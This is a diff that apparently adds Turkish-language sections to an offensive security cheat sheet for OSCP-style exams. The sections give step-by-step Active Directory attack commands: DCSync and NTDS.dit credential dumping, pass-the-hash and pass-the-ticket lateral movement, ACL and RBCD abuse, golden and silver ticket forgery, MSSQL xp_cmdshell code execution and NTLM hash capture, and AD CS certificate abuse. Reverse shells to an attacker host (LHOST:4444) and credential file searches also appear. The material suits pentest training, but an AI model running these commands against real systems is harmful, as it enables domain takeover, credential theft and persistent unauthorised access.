+impacket-secretsdump -just-dc-user Administrator DOMAIN/KULLANICI:PAROLA@DC
+```
+Pass-the-Hash ile DCSync:
+```bash
+impacket-secretsdump -just-dc -hashes :NTHASH DOMAIN/KULLANICI@DC
+```
+
+## Adım 3 — mimikatz ile DCSync (Windows tarafı)
+Hedefte yeterli yetkin varsa, ağ üzerinden tek kullanıcı çekme:
+```text
+lsadump::dcsync /domain:DOMAIN /user:krbtgt
+lsadump::dcsync /domain:DOMAIN /user:Administrator
+lsadump::dcsync /domain:DOMAIN /all /csv
+```
+> tip: PowerShell'den çalıştıracaksan `Invoke-Mimikatz` ya da doğrudan `mimikatz.exe "lsadump::dcsync /user:krbtgt" exit`. AMSI/AV varsa `> help-amsi` bölümüne bak.
+
+## Adım 4 — Offline NTDS.dit (DC'de SeBackup/diskshadow ile)
+NTDS.dit kilitlidir; gölge kopyadan veya `ntdsutil` ile al:
+```cmd
+ntdsutil "ac i ntds" "ifm" "create full C:\Windows\Temp\ifm" q q
+```
+Sonra `ntds.dit` + `SYSTEM` hive'ını Kali'ye indir ve offline parse et:
+```bash
+impacket-secretsdump -ntds ntds.dit -system system.hive LOCAL
+```
+
+## Adım 5 — Çıktıyı kullan (Pass-the-Hash)
+```bash
+impacket-psexec -hashes :8846f7eaee8fb117ad06bdd830b7586c Administrator@DC
+evil-winrm -i DC -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c
+crackmapexec smb HEDEF -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c
+```
+> win: `krbtgt` NT hash'ini aldıysan domain'i ele geçirdin: **Golden Ticket** üretip istediğin kullanıcı/host olarak gir (bkz. `> ad-tickets`). DCSync = domain over.
+
+> warn: Hash formatı `LM:NT`. Modern sistemlerde LM yok, `aad3b435b51404eeaad3b435b51404ee` (boş LM) görürsün. PtH'de NT kısmını kullan: `-hashes :NT`.
+</script>
+
+<script type="text/markdown" data-id="ad-lateral" data-group="ad" data-title="Yatay Hareket: PsExec/WMI/WinRM + PtH/PtT" data-difficulty="Ref" data-tags="psexec, wmiexec, smbexec, atexec, evil-winrm, pass the hash, pass the ticket, overpass, runas netonly, krb5ccname, impacket, lateral" data-summary="Bulunan parola/hash/ticket ile diğer makinelerde komut çalıştır.">
+> info: **Ne zaman?** Elinde bir kimlik (parola, NT hash veya Kerberos ticket) var ve **başka bir makinede** (veya DC'de) komut çalıştırmak istiyorsun. Hangi araç çalışır, hangi porta/yetkiye ihtiyacın olduğuna karar ver.
+
+## Hangi araç ne zaman?
+| Araç | Port/Gereksinim | Yetki | Not |
+|---|---|---|---|
+| `impacket-psexec` | 445 (ADMIN$) | Yerel admin | SYSTEM shell, diske servis yazar (gürültülü) |
+| `impacket-wmiexec` | 135 + 445 | Yerel admin | Dosyasız, yarı-interaktif, sessiz (tercih et) |
+| `impacket-smbexec` | 445 | Yerel admin | Servis tabanlı, AV'yi atlatabilir |
+| `impacket-atexec` | 445 | Yerel admin | Scheduled task ile tek komut |
+| `impacket-dcomexec` | 135 (DCOM) | Yerel admin | psexec'e alternatif |
+| `evil-winrm` | 5985/5986 | Remote Mgmt Users | En rahat interaktif PowerShell shell |
+| `crackmapexec -x` | 445 | Yerel admin | Çok hostta tek komut, spray |
+
+## Adım 1 — Parola ile (en basit)
+```bash
+impacket-psexec DOMAIN/KULLANICI:PAROLA@HEDEF
+impacket-wmiexec DOMAIN/KULLANICI:PAROLA@HEDEF
+evil-winrm -i HEDEF -u KULLANICI -p PAROLA
+```
+WinRM açık mı kontrol:
+```bash
+crackmapexec winrm HEDEF -u KULLANICI -p PAROLA
+nmap -p5985,5986 HEDEF
+```
+
+## Adım 2 — Pass-the-Hash (parola yok, NT hash var)
+```bash
+impacket-psexec -hashes :NTHASH DOMAIN/KULLANICI@HEDEF
+impacket-wmiexec -hashes :NTHASH DOMAIN/KULLANICI@HEDEF
+evil-winrm -i HEDEF -u KULLANICI -H NTHASH
+crackmapexec smb HEDEF -u KULLANICI -H NTHASH -x "whoami"
+```
+> tip: WinRM PtH için hesabın **Remote Management Users** veya admin olması gerekir. SMB PtH için yerel admin yeterli.
+
+## Adım 3 — Pass-the-Ticket (Kerberos .ccache)
+Ticket'ı ortam değişkenine koy, `-k -no-pass` kullan:
+```bash
+export KRB5CCNAME=/path/ticket.ccache
+impacket-psexec -k -no-pass DOMAIN/KULLANICI@HEDEF.fqdn
+impacket-wmiexec -k -no-pass DOMAIN/KULLANICI@HEDEF.fqdn
+```
+> warn: Kerberos'ta **FQDN** kullan (IP değil!) ve makine saati DC ile senkron olmalı. Saat kayması varsa: `sudo ntpdate DC` veya `sudo rdate -n DC`.
+
+## Adım 4 — Ticket üret: getTGT (parola/hash → TGT)
+```bash
+impacket-getTGT DOMAIN/KULLANICI:PAROLA -dc-ip DC
+impacket-getTGT -hashes :NTHASH DOMAIN/KULLANICI -dc-ip DC
+export KRB5CCNAME=KULLANICI.ccache
+```
+Bu **Overpass-the-Hash** (pass-the-key): NT hash → TGT → istediğin servise erişim.
+
+## Adım 5 — Windows tarafı (runas /netonly)
+Domain'e join olmayan makinede/elindeki shell'de farklı kimlikle ağ erişimi:
+```cmd
+runas /netonly /user:DOMAIN\KULLANICI "powershell"
+```
+mimikatz ile PtH (yeni cmd SYSTEM token'ıyla):
+```text
+sekurlsa::pth /user:Administrator /domain:DOMAIN /ntlm:NTHASH /run:cmd.exe
+```
+mimikatz Pass-the-Ticket:
+```text
+kerberos::ptt ticket.kirbi
+```
+
+## Adım 6 — winrs (yerel araç)
+```cmd
+winrs -r:HEDEF -u:DOMAIN\KULLANICI -p:PAROLA "whoami"
+```
+> win: `impacket-psexec` ve `impacket-wmiexec` yerel admin token'ıyla `nt authority\system` verir — hedef makinede direkt SYSTEM'sin. Sonra `> ad-dump-dcsync` ile hash'leri al, bir sonraki makineye sıçra.
+
+> note: Sınavda öncelik: **wmiexec** (sessiz) → olmazsa **psexec** → WinRM açıksa **evil-winrm**. Çok hostta yetki taraması için `crackmapexec smb subnet/24 -u U -H HASH` ve `(Pwn3d!)` yazan hostlara odaklan.
+</script>
+
+<script type="text/markdown" data-id="ad-acl-abuse" data-group="ad" data-title="ACL & Delegation Abuse (GenericAll, GMSA, Shadow Creds)" data-difficulty="Ref" data-tags="genericall, genericwrite, writedacl, writeowner, forcechangepassword, addmember, gmsa, readgmsapassword, shadow credentials, certipy, pywhisker, bloodyad, powerview, dacledit" data-summary="BloodHound'da çıkan ACL kenarlarını istismar: parola değiştir, gruba ekle, GMSA oku, shadow cred.">
+> info: **Ne zaman?** BloodHound bir hesabından başka bir nesneye doğru bir **ACL kenarı** (edge) gösteriyor: GenericAll, GenericWrite, WriteDACL, WriteOwner, ForceChangePassword, AddMember, ReadGMSAPassword... Her kenarın bir istismarı vardır. Aşağıda kenar → komut eşlemesi.
+
+## Edge → İstismar tablosu
+| BloodHound Edge | İstismar | Sonuç |
+|---|---|---|
+| ForceChangePassword | parola sıfırla | hedef kullanıcıya geç |
+| GenericAll / GenericWrite (user) | shadow cred veya targeted kerberoast | TGT / hash |
+| GenericAll / WriteProperty (group) | gruba kendini ekle | grup yetkileri |
+| WriteDACL | kendine DCSync ver | tüm domain hash |
+| WriteOwner | önce sahip ol, sonra WriteDACL | tam kontrol |
+| GenericAll (computer) | RBCD kur (bkz `> ad-rbcd`) | SYSTEM impersonate |
+| ReadGMSAPassword | gMSA NT hash oku | servis hesabı PtH |
+| AddSelf | gruba kendini ekle | grup yetkileri |
+
+## Adım 1 — ForceChangePassword (hedef parolasını sıfırla)
+```bash
+net rpc password "HEDEFKULLANICI" "YeniParola123!" -U "DOMAIN/KULLANICI%PAROLA" -S DC
+```
+bloodyAD ile:
+```bash
+bloodyAD -u KULLANICI -p PAROLA -d DOMAIN --host DC set password HEDEFKULLANICI 'YeniParola123!'
+```
+impacket ile:
+```bash
+impacket-changepasswd -newpass 'YeniParola123!' DOMAIN/HEDEFKULLANICI@DC -altuser KULLANICI -altpass PAROLA -reset
+```
+
+## Adım 2 — GenericAll/GenericWrite (user) → Targeted Kerberoast
+Hedefe geçici SPN ekleyip kerberoast et, sonra SPN'i kaldır:
+```bash
+python3 targetedKerberoast.py -v -d DOMAIN -u KULLANICI -p PAROLA --request-user HEDEFKULLANICI
+hashcat -m 13100 hash.txt rockyou.txt
+```
+
+## Adım 3 — GenericAll/GenericWrite (user) → Shadow Credentials
+Hedefin `msDS-KeyCredentialLink` alanına anahtar yaz → PKINIT ile TGT al (parola değiştirmeden, sessiz):
+```bash
+certipy-ad shadow auto -u KULLANICI@DOMAIN -p PAROLA -account HEDEFKULLANICI -dc-ip DC
+```
+pywhisker + getTGT ile manuel:
+```bash
+python3 pywhisker.py -d DOMAIN -u KULLANICI -p PAROLA --target HEDEFKULLANICI --action add
+python3 gettgtpkinit.py -cert-pfx out.pfx -pfx-pass PFXPAROLA DOMAIN/HEDEFKULLANICI out.ccache
+```
+> tip: Shadow credentials parolayı **değiştirmez** (iz bırakmaz) — ForceChangePassword'a göre tercih edilir. Domain Functional Level 2016+ ve DC'de sertifika (KDC cert) gerekir.
+
+## Adım 4 — GenericAll on Group → kendini ekle
+```bash
+bloodyAD -u KULLANICI -p PAROLA -d DOMAIN --host DC add groupMember "Hedef Grup" KULLANICI
+net rpc group addmem "Hedef Grup" KULLANICI -U "DOMAIN/KULLANICI%PAROLA" -S DC
+```
+Windows tarafı (PowerView):
+```powershell
+Add-DomainGroupMember -Identity 'Hedef Grup' -Members KULLANICI
+```
+
+## Adım 5 — WriteDACL → kendine DCSync hakkı ver
+```bash
+impacket-dacledit -action 'write' -rights 'DCSync' -principal KULLANICI -target-dn 'DC=domain,DC=local' DOMAIN/KULLANICI:PAROLA
+```
+Sonra `> ad-dump-dcsync` ile `-just-dc` çek. PowerView ile:
+```powershell
+Add-DomainObjectAcl -TargetIdentity "DC=domain,DC=local" -PrincipalIdentity KULLANICI -Rights DCSync
+```
+
+## Adım 6 — ReadGMSAPassword → gMSA NT hash oku
+```bash
+python3 gMSADumper.py -u KULLANICI -p PAROLA -d DOMAIN
+```
+bloodyAD ile:
+```bash
+bloodyAD -u KULLANICI -p PAROLA -d DOMAIN --host DC get object 'svc_apache$' --attr msDS-ManagedPassword
+```
+Windows tarafı (Heist kutusu yöntemi):
+```cmd
+GMSAPasswordReader.exe --accountname svc_apache
+```
+Çıkan NT hash ile PtH:
+```bash
+evil-winrm -i HEDEF -u 'svc_apache$' -H NTHASH
+```
+
+## Adım 7 — WriteOwner → önce sahip ol
+```bash
+impacket-owneredit -action write -new-owner KULLANICI -target HEDEFKULLANICI DOMAIN/KULLANICI:PAROLA
+impacket-dacledit -action write -rights FullControl -principal KULLANICI -target HEDEFKULLANICI DOMAIN/KULLANICI:PAROLA
+```
+> win: Zincirin sonu genelde: ACL → parola sıfırla/shadow cred → ayrıcalıklı kullanıcı → `> ad-dump-dcsync` → **Domain Admin**. Vault ve Nara kutuları tam olarak bu ACL zincirini kullanır.
+
+> note: Önce BloodHound'u `bloodhound-python -u U -p P -d DOMAIN -ns DC -c All` ile topla, **Shortest Path to Domain Admins** ve sahip olduğun node'a sağ tık → **Mark as Owned** → outbound edge'lere bak.
+</script>
+
+<script type="text/markdown" data-id="ad-rbcd" data-group="ad" data-title="Resource-Based Constrained Delegation (RBCD)" data-difficulty="Ref" data-tags="rbcd, resource based constrained delegation, addcomputer, rbcd.py, getST, s4u, impersonate, msds-allowedtoactonbehalf, resourced, machineaccountquota" data-summary="GenericWrite/MachineAccountQuota ile RBCD kur, getST ile Administrator taklit et (Resourced).">
+> info: **Ne zaman?** Bir **bilgisayar hesabı** (TARGET$) üzerinde `GenericWrite`/`GenericAll`/`WriteProperty` (özellikle `msDS-AllowedToActOnBehalfOfOtherIdentity`) yetkin var. Ayrıca bir hesabı kontrol etmen lazım: ya `MachineAccountQuota > 0` ile kendi sahte bilgisayarını oluşturursun, ya da elindeki bir hesabı kullanırsın. Sonuç: TARGET üzerinde **Administrator taklidi** (impersonate) → SYSTEM.
+
+## Adım 0 — Ön kontroller
+MachineAccountQuota kaç (varsayılan 10, hesap eklemeye izin verir mi)?
+```bash
+crackmapexec ldap DC -u KULLANICI -p PAROLA -M maq
+```
+TARGET$ üzerinde yazma yetkin BloodHound'da görünüyor mu (GenericWrite/GenericAll on computer)?
+
+## Adım 1 — Sahte bilgisayar hesabı oluştur
+```bash
+impacket-addcomputer -computer-name 'ATTACKERSYSTEM$' -computer-pass 'Passw0rd123!' -dc-ip DC DOMAIN/KULLANICI:PAROLA
+```
+Doğrula:
+```bash
+crackmapexec smb DC -u 'ATTACKERSYSTEM$' -p 'Passw0rd123!'
+```
+> tip: MachineAccountQuota=0 ise hesap ekleyemezsin — bunun yerine zaten kontrol ettiğin bir bilgisayar/servis hesabını `-delegate-from` olarak kullan.
+
+## Adım 2 — RBCD'yi yaz (TARGET$ üzerine)
+TARGET$'a "ATTACKERSYSTEM$ adına davranabilir" yetkisini yaz:
+```bash
+impacket-rbcd -delegate-to 'TARGET$' -delegate-from 'ATTACKERSYSTEM$' -action write -dc-ip DC DOMAIN/KULLANICI:PAROLA
+```
+Yazıldığını oku:
+```bash
+impacket-rbcd -delegate-to 'TARGET$' -action read -dc-ip DC DOMAIN/KULLANICI:PAROLA
+```
+
+## Adım 3 — S4U ile Administrator için TGS al
+```bash
+impacket-getST -spn cifs/target.domain.local -impersonate Administrator -dc-ip DC 'DOMAIN/ATTACKERSYSTEM$:Passw0rd123!'
+```
+Bu `Administrator@cifs_target.domain.local@DOMAIN.ccache` üretir.
+
+## Adım 4 — Ticket ile bağlan
+```bash
+export KRB5CCNAME='Administrator@cifs_target.domain.local@DOMAIN.ccache'
+impacket-psexec -k -no-pass target.domain.local
+impacket-secretsdump -k -no-pass target.domain.local
+```
+Diğer SPN'ler (host, ldap, http) ile farklı servisler:
+```bash
+impacket-getST -spn 'host/target.domain.local' -impersonate Administrator 'DOMAIN/ATTACKERSYSTEM$:Passw0rd123!'
+impacket-getST -spn 'ldap/dc.domain.local' -impersonate Administrator 'DOMAIN/ATTACKERSYSTEM$:Passw0rd123!'
+```
+> win: `psexec -k -no-pass` ile TARGET üzerinde `nt authority\system` shell alırsın. **Resourced** kutusu tam olarak budur: `L.Livingstone` → `GenericAll` over `RESOURCEDC$` → RBCD → DC'de SYSTEM.
+
+> note: **Constrained Delegation** (klasik): hesabın `msDS-AllowedToDelegateTo` set ise `getST -spn ... -impersonate Administrator` doğrudan o hesabın creds'iyle. **Unconstrained Delegation**: makineyi ele geçir → TGT'leri belleğe düşür (`Rubeus monitor` / printer bug ile DC$ TGT yakala). RBCD = en yaygın sınav yolu.
+
+> warn: Kerberos saat senkronu şart: `sudo ntpdate DC`. SPN'de **FQDN** kullan, IP koyma. `ATTACKERSYSTEM$` adını `$` ile ve tek tırnak içinde yaz (shell `$` yememesi için).
+</script>
+
+<script type="text/markdown" data-id="ad-tickets" data-group="ad" data-title="Silver / Golden / Diamond Ticket" data-difficulty="Ref" data-tags="golden ticket, silver ticket, ticketer, mimikatz, krbtgt, domain sid, kerberos, persistence, diamond" data-summary="krbtgt/servis hash ile sahte Kerberos bileti üret — kalıcılık ve erişim.">
+> info: **Ne zaman?** Elinde `krbtgt` NT hash'i varsa (DCSync sonrası) → **Golden Ticket** (her şey, kalıcılık). Bir servis hesabının hash'i varsa → **Silver Ticket** (sadece o SPN, ama DC'ye dokunmadan, sessiz). Domain SID gerekir.
+
+> warn: Bilet sahteciliği yüksek etkili bir kalıcılık tekniğidir. **Sadece yetkili lab/sınav** ortamında kullan. Golden ticket DC trafiği üretmez ama domain'i tamamen ele geçirir.
+
+## Adım 0 — Domain SID'i al
+```bash
+impacket-lookupsid DOMAIN/KULLANICI:PAROLA@DC | grep "Domain SID"
+```
+Windows tarafı:
+```powershell
+Get-DomainSID
+```
+SID `S-1-5-21-...` formatında, sondaki RID'siz domain kök kısmını al.
+
+## Adım 1 — Golden Ticket (krbtgt hash + domain SID)
+impacket ile (Administrator olarak her yere):
+```bash
+impacket-ticketer -nthash KRBTGT_NTHASH -domain-sid S-1-5-21-XXXX-YYYY-ZZZZ -domain DOMAIN Administrator
+export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass DC.domain.local
+```
+AES anahtarıyla (daha sessiz, tercih edilir):
+```bash
+impacket-ticketer -aesKey KRBTGT_AES256 -domain-sid S-1-5-21-XXXX -domain DOMAIN Administrator
+```
+mimikatz tarafı:
+```text
+kerberos::golden /user:Administrator /domain:DOMAIN /sid:S-1-5-21-XXXX /krbtgt:KRBTGT_NTHASH /ptt
+```
+
+## Adım 2 — Silver Ticket (servis hash + belirli SPN)
+DC'ye TGT istemeden doğrudan servise erişim (ör. CIFS, HOST, MSSQL):
+```bash
+impacket-ticketer -nthash SERVICE_NTHASH -domain-sid S-1-5-21-XXXX -domain DOMAIN -spn cifs/target.domain.local Administrator
+export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass target.domain.local
+```
+mimikatz tarafı:
+```text
+kerberos::golden /user:Administrator /domain:DOMAIN /sid:S-1-5-21-XXXX /target:target.domain.local /service:cifs /rc4:SERVICE_NTHASH /ptt
+```
+> tip: Silver ticket için servis hesabının NT hash'i yeter (kerberoast ile kırdığın parolanın NT hash'i de olur). DC ile konuşmaz → **çok sessiz**. SPN servisini doğru seç: dosya için `cifs`, WMI/psexec için `host`+`cifs`, MSSQL için `MSSQLSvc`.
+
+## Adım 3 — Diamond Ticket (kısa)
+Gerçek bir TGT'yi krbtgt hash'iyle deşifre edip içeriğini değiştirir — golden'dan daha az tespit edilebilir (gerçek PAC):
+```bash
+impacket-ticketer -request -impersonate Administrator -domain DOMAIN -user KULLANICI -password PAROLA -nthash KRBTGT_NTHASH -domain-sid S-1-5-21-XXXX
+```
+> win: Golden ticket ile `psexec -k -no-pass DC` → **Domain Admin / SYSTEM**. krbtgt parolası 2 kez sıfırlanmadıkça bilet geçerli kalır (kalıcılık).
+
+> note: Sınavda genelde golden ticket'a gerek kalmaz — DCSync ile Administrator hash'i alıp PtH yeterlidir. Silver ticket ise MSSQL/CIFS erişiminde işe yarar (Nagoya kutusunda silver ticket → mssqlclient yolu var).
+</script>
+
+<script type="text/markdown" data-id="ad-mssql" data-group="ad" data-title="AD'de MSSQL İstismarı" data-difficulty="Ref" data-tags="mssql, mssqlclient, xp_cmdshell, impersonate, execute as, linked server, unc path, hash capture, responder, ntlm relay, seimpersonate" data-summary="mssqlclient ile xp_cmdshell, impersonation, linked server ve UNC hash yakalama.">
+> info: **Ne zaman?** Bir MSSQL hesabı (sysadmin veya impersonation yapılabilen) elinde. Hedefler: `xp_cmdshell` ile RCE, başka login'e geçiş (impersonation), linked server üzerinden başka sunucuya sıçrama, UNC path ile NTLM hash yakalama. MSSQL servis hesabı genelde **SeImpersonate** taşır → Potato → SYSTEM.
+
+## Adım 1 — Bağlan
+SQL auth:
+```bash
+impacket-mssqlclient DOMAIN/KULLANICI:PAROLA@HEDEF
+```
+Windows auth (domain hesabı):
+```bash
+impacket-mssqlclient DOMAIN/KULLANICI:PAROLA@HEDEF -windows-auth
+```
+Kerberos / silver ticket ile:
+```bash
+export KRB5CCNAME=ticket.ccache
+impacket-mssqlclient -k HEDEF.domain.local
+```
+
+## Adım 2 — xp_cmdshell ile RCE
+```sql
+enable_xp_cmdshell
+xp_cmdshell whoami
+xp_cmdshell "powershell -e BASE64_REVSHELL"
+```
+Manuel SQL ile:
+```sql
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+```
+
+## Adım 3 — Impersonation (EXECUTE AS LOGIN)
+Hangi login'leri taklit edebiliyorsun:
+```sql
+enum_impersonate
+```
+sa'ya yüksel:
+```sql
+EXECUTE AS LOGIN = 'sa';
+SELECT SYSTEM_USER;
+```
+mssqlclient kısayolu:
+```sql
+exec_as_login sa
+```
+
+## Adım 4 — Linked Servers (başka sunucuya sıçra)
+```sql
+enum_links
+```
+Bağlı sunucuda komut çalıştır:
+```sql
+EXECUTE('xp_cmdshell ''whoami''') AT [LINKED_SERVER]
+EXECUTE('sp_configure ''xp_cmdshell'',1; reconfigure;') AT [LINKED_SERVER]
+```
+mssqlclient kısayolu:
+```sql
+use_link LINKED_SERVER
+```
+
+## Adım 5 — UNC path ile NTLM hash yakala
+Kali'de dinleyici aç:
+```bash
+responder -I tun0 -v
+```
+MSSQL'i kendi paylaşımına bağlanmaya zorla (servis hesabının hash'i düşer):
+```sql
+EXEC master..xp_dirtree '\\KALI\share\x'
+EXEC master..xp_subdirs '\\KALI\share\x'
+EXEC master..xp_fileexist '\\KALI\share\x'
+```
+Yakalanan NetNTLMv2'yi kır:
+```bash
+hashcat -m 5600 hash.txt rockyou.txt
+```
+Ya da relay et (SMB signing kapalıysa):
+```bash
+impacket-ntlmrelayx -t smb://OTHER_HOST -smb2support
+```
+
+## Adım 6 — SYSTEM'e çık (Potato)
+xp_cmdshell ile aldığın shell genelde MSSQL servis hesabı (SeImpersonate açık):
+```cmd
+whoami /priv
+```
+SeImpersonate görüyorsan Potato ile SYSTEM (detay için `> s1-seimpersonate`):
+```cmd
+PrintSpoofer64.exe -i -c cmd
+GodPotato -cmd "cmd /c whoami"
+```
+> win: MSSQL servis hesabı → xp_cmdshell → SeImpersonate → **PrintSpoofer/GodPotato → SYSTEM**. Nagoya kutusu tam bu zincir: silver ticket → mssqlclient → xp_cmdshell → PrintSpoofer64.exe → SYSTEM.
+
+> note: `xp_cmdshell` kapalıysa `enable_xp_cmdshell` (mssqlclient otomatik açar) veya `sp_configure` kullan. Çıktı görmüyorsan revshell çek. Linked server zincirinde her atlamada yetki değişebilir, `SELECT SYSTEM_USER` ile kim olduğunu kontrol et.
+</script>
+
+<script type="text/markdown" data-id="ad-certipy" data-group="ad" data-title="AD CS İstismarı (ESC1–ESC8, Certipy)" data-difficulty="Ref" data-tags="adcs, certipy, esc1, esc8, certificate, pkinit, pass the cert, ntlmrelay, vulnerable template, certificate authority" data-summary="Sertifika servisini istismar et: certipy find/req, ESC1 alt-name, sertifikayla TGT/NT-hash.">
+> info: **Ne zaman?** Domain'de **AD CS** (Certificate Services / sertifika otoritesi) var ve bir template yanlış yapılandırılmış. Düşük yetkili bir kullanıcı, kendisine **Administrator olarak** sertifika çıkarabiliyorsa (ESC1) → PKINIT ile TGT → NT hash → Domain Admin. Modern AD'de çok yaygın ve güçlü bir yol. **Nara** kutusu ESC1 kullanır.
+
+## Adım 1 — Zafiyetli template'leri bul
+```bash
+certipy-ad find -u KULLANICI@DOMAIN -p PAROLA -dc-ip DC -vulnerable -stdout
+```
+Daha geniş (BloodHound çıktısı + tüm CA bilgisi):
+```bash
+certipy-ad find -u KULLANICI@DOMAIN -p PAROLA -dc-ip DC -enabled
+```
+Çıktıda `[!] Vulnerabilities` altında `ESC1`, `ESC2`, `ESC8`... ara.
+
+## Adım 2 — ESC1: enrollee supplies subject (alt-name)
+Template düşük yetkiliye açık VE `ENROLLEE_SUPPLIES_SUBJECT` set → istediğin UPN ile sertifika al:
+```bash
+certipy-ad req -u KULLANICI@DOMAIN -p PAROLA -dc-ip DC -ca CA-NAME -template VULN-TEMPLATE -upn administrator@DOMAIN
+```
+Bu `administrator.pfx` üretir.
+
+## Adım 3 — Sertifikayla kimlik doğrula (TGT + NT hash)
+```bash
+certipy-ad auth -pfx administrator.pfx -dc-ip DC
+```
+Çıktı: Administrator için **TGT (.ccache)** + **NT hash**. Sonra:
+```bash
+export KRB5CCNAME=administrator.ccache
+impacket-secretsdump -k -no-pass DC.domain.local
+evil-winrm -i DC -u administrator -H ADMIN_NTHASH
+```
+> tip: Saat kayması "KRB_AP_ERR_SKEW" verirse `sudo ntpdate DC` veya `certipy auth ... -ns DC`. UPN'i `administrator@DOMAIN` tam yaz (sadece `administrator` değil).
+
+## Adım 4 — Diğer ESC'ler (kısa referans)
+| ESC | Zafiyet | İstismar |
+|---|---|---|
+| ESC1 | Enrollee supplies subject | `req -upn administrator@DOMAIN` |
+| ESC2 | Any Purpose EKU | herhangi bir amaçla cert → auth |
+| ESC3 | Enrollment Agent | başkası adına enroll |
+| ESC4 | Template üzerinde yazma yetkisi | template'i ESC1'e çevir (`-write-default-configuration`) |
+| ESC6 | CA'da EDITF_ATTRIBUTESUBJECTALTNAME2 | herhangi template + `-upn` |
+| ESC8 | Web enrollment + NTLM relay | `ntlmrelayx -t .../certsrv` |
+
+## Adım 5 — ESC8 (web enrollment NTLM relay)
+CA'nın HTTP enrollment'ı açıksa, bir makine hesabını relay et:
+```bash
+impacket-ntlmrelayx -t http://CA/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
+```
+Sonra DC$'i (printer bug / PetitPotam ile) sana auth olmaya zorla:
+```bash
+python3 PetitPotam.py KALI DC_IP
+```
+Relay sonucu DC için PFX → `certipy auth` → DC hash.
+
+## Adım 6 — ESC4 (template'e yazma → ESC1'e çevir)
+```bash
+certipy-ad template -u KULLANICI@DOMAIN -p PAROLA -template VULN-TEMPLATE -write-default-configuration
+```
+Sonra Adım 2 (ESC1) gibi `req -upn administrator@DOMAIN`.
+> win: `certipy auth -pfx administrator.pfx` Administrator'ın NT hash'ini verir → `evil-winrm -H` veya `secretsdump -k` → **Domain Admin**. Sertifikalar parola değişiminden etkilenmez → güçlü kalıcılık.
+
+> note: Sınavda AD CS gördüğünde (port 443/certsrv, `certutil`, CA rolü) hemen `certipy find -vulnerable` çalıştır. ESC1 en sık çıkandır. Nara: `certipy req -upn administrator@nara-security.com` → `certipy auth` → Administrator hash → Domain Admin.
+</script>
+
+<script type="text/markdown" data-id="s11-runas-creds" data-group="scenario" data-title="Bulunan Parola → Admin (runas / RunasCs)" data-difficulty="Kolay" data-tags="runas, runascs, password reuse, parola tekrarı, savecred, psexec localhost, credentials, admin, nickel" data-summary="Bir yerde parola buldun (config, not, gpg, reuse). O parolayla admin/SYSTEM çalıştır.">
+> info: **Ne zaman bu senaryo?** Düşük yetkili bir shell'desin ama bir yerde **açık parola** buldun: bir config dosyası (`web.config`, `unattend.xml`, `*.ini`, `.php`), PowerShell history (`ConsoleHost_history.txt`), bir not (`passwords.txt`), `gpg`/`ssh` key ile şifrelenmiş bir veri, ya da web/DB/IMAP cred'i. Çoğu OSCP/PG kutusunda bu parola **Administrator (veya başka bir local admin) hesabında tekrar kullanılır** (password reuse). Amaç: o parolayla yüksek yetkili context'te komut çalıştırmak.
+
+## Adım 1 — Parolayı topla ve adayları belirle
+Sık parola kaynakları:
+```cmd
+type C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+type C:\inetpub\wwwroot\web.config
+type C:\Windows\Panther\Unattend.xml
+findstr /si password *.xml *.ini *.txt *.config *.php 2>nul
+reg query HKLM /f password /t REG_SZ /s
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+```
+Hangi kullanıcılar admin? Onları hedef al:
+```cmd
+net user
+net localgroup administrators
+```
+
+## Adım 2 — Hedef hesabı doğrula (parola gerçekten çalışıyor mu?)
+Kali'den ağ üzerinden hızlıca test et (network logon, lokal etkileşim gerekmez):
+```bash
+nxc smb HEDEF -u Administrator -p 'PAROLA'
+crackmapexec smb HEDEF -u Administrator -p 'PAROLA'
+```
+`(Pwn3d!)` görürsen hesap local admin demektir — doğrudan komut çalıştırabilirsin.
+
+## Adım 3a — RunasCs.exe (en güvenilir, non-interaktif + reverse)
+`runas`'ın aksine **RunasCs** interaktif olmayan shell'lerden (webshell, nc) çalışır ve doğrudan reverse shell verir. Önce Kali'de dinleyici:
+```bash
+nc -lvnp 4444
+```
+Hedefte (önce RunasCs.exe transfer et — bkz. Dosya Transferi):
+```cmd
+RunasCs.exe Administrator PAROLA "cmd.exe" -r LHOST:4444
+```
+Sadece test (kimim?):
+```cmd
+RunasCs.exe Administrator PAROLA "cmd /c whoami"
+```
+Domain hesabı için:
+```cmd
+RunasCs.exe KULLANICI PAROLA "cmd.exe" -d DOMAIN -r LHOST:4444
+```
+> tip: RunasCs `-l` ile logon type seçtirir. Reverse shell takılırsa `-l 2` (interactive) ya da `-l 9` (new credentials) dene. `-r` reverse, `--bypass-uac` UAC bypass denemesi içindir.
+
+## Adım 3b — runas /savecred (interaktif konsolun varsa, ör. RDP)
+RDP/etkileşimli oturumdaysan:
+```cmd
+runas /user:Administrator /savecred cmd.exe
+```
+`/savecred` daha önce parola kaydedilmişse parola sormaz. İlk seferde parolayı manuel girersin (etkileşimli pencere). Bu yüzden webshell'den **çalışmaz** — onun için Adım 3a'yı kullan.
+
+## Adım 3c — Local psexec / evil-winrm / wmiexec (ağ üzerinden Kali'den)
+Parolayı bulduğunda en temizi Kali'den direkt admin shell almaktır:
+```bash
+impacket-psexec Administrator:'PAROLA'@HEDEF
+impacket-wmiexec Administrator:'PAROLA'@HEDEF
+evil-winrm -i HEDEF -u Administrator -p 'PAROLA'
+```
+psexec doğrudan **NT AUTHORITY\SYSTEM** verir (servis olarak çalışır). Hedef üzerinde 127.0.0.1'e karşı da çalıştırabilirsin:
+```cmd
+PsExec64.exe -accepteula -i -s \\localhost cmd.exe
+```
+
+## Adım 4 — Nickel kutusu örneği (gpg ile şifreli parola → admin)
+Nickel'de SSH ile `ariah` olarak girersin, sonra parola korumalı bir PDF'ten yeni bir endpoint çıkar; ama klasik password-reuse akışı şöyle görünür (config/gpg'den çıkan parolayı admin'e uygulamak):
+```bash
+# gpg ile şifrelenmiş bir not bulduysan (passphrase reuse):
+gpg --batch --passphrase 'BULUNAN_PASS' -d secret.gpg
+```
+Çıkan parolayı doğrula ve admin shell al:
+```bash
